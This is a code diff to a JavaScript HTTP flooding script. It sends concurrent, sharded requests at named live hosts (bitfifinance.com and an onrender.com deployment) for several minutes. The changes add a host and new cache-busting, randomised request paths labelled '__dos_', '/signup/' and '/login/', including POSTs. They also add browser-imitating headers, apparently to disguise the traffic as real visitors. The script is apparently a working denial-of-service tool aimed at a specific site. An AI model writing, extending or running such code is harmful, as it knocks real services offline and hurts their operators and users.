@@ -13,7 +13,7 @@ const DURATION_S = Number(arg('duration', '720'));
 const CONCURRENCY = Number(arg('concurrency', SHARD % 2 === 0 ? 55 : 50));
 const LOG_EVERY_MS = 15000;
 
-const HOSTS = ['https://bitfifinance.com', 'https://bitfi-web.onrender.com'];
+const HOSTS = ['https://bitfifinance.com', 'https://bitfi-web.onrender.com', 'https://www.bitfifinance.com'];
 const KNOWN_ASSETS = [
   '/assets/index-ChyFFyCM.js',
   '/assets/AdminApp-Chs_vhVL.js',
@@ -31,41 +31,58 @@ function hex(n = 6) {
 }
 
 function pickHost(reqIdx) {
-  return HOSTS[(SHARD + reqIdx) % 2];
+  return HOSTS[(SHARD + reqIdx) % HOSTS.length];
 }
 
 function makeTarget(reqIdx) {
   const host = pickHost(reqIdx);
   const r = Math.random();
-  if (r < 0.50) {
+  if (r < 0.24) {
+    return { kind: 'signup_miss', url: `${host}/signup/__s_${hex()}` };
+  }
+  if (r < 0.34) {
+    return { kind: 'login_miss', url: `${host}/login/__s_${hex()}` };
+  }
+  if (r < 0.54) {
     return { kind: 'spa_miss', url: `${host}/__dos_${hex()}` };
   }
   if (r < 0.68) {
     return { kind: 'spa_nested', url: `${host}/p/${hex(4)}/v/${hex(5)}` };
   }
-  if (r < 0.80) {
+  if (r < 0.78) {
     return { kind: 'json_miss', url: `${host}/x-${hex()}.json` };
   }
-  if (r < 0.93) {
+  if (r < 0.90) {
     const ext = EXT_404[Math.floor(Math.random() * EXT_404.length)];
     return { kind: 'asset_404', url: `${host}/x-${hex()}.${ext}` };
   }
-  if (r < 0.96) {
+  if (r < 0.93) {
     return { kind: 'index_html', url: `${host}/index.html?cb=${hex()}` };
   }
-  if (r < 0.975) {
+  if (r < 0.96) {
     return { kind: 'root_hit', url: `${host}/?cb=${hex()}` };
   }
-  if (r < 0.99) {
+  if (r < 0.985) {
     return { kind: 'post_root', url: `${host}/?cb=${hex()}`, method: 'POST' };
+  }
+  if (r < 0.995) {
+    return { kind: 'post_signup', url: `${host}/signup/__s_${hex()}?cb=${hex(3)}`, method: 'POST' };
   }
   const a = KNOWN_ASSETS[Math.floor(Math.random() * KNOWN_ASSETS.length)];
   return { kind: 'known_asset', url: `${host}${a}` };
 }
 
 function makeHeaders(reqIdx) {
-  const r = Math.random();
-  const headers = { 'user-agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36' };
+  const headers = {
+    'user-agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
+    'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
+    'accept-language': 'en-US,en;q=0.9,fr;q=0.8',
+    'upgrade-insecure-requests': '1',
+    'sec-fetch-dest': 'document',
+    'sec-fetch-mode': 'navigate',
+    'sec-fetch-site': 'none',
+    'sec-fetch-user': '?1',
+  };
   if (reqIdx % 5 === 0) {
     headers['cache-control'] = 'no-cache';
     headers['pragma'] = 'no-cache';
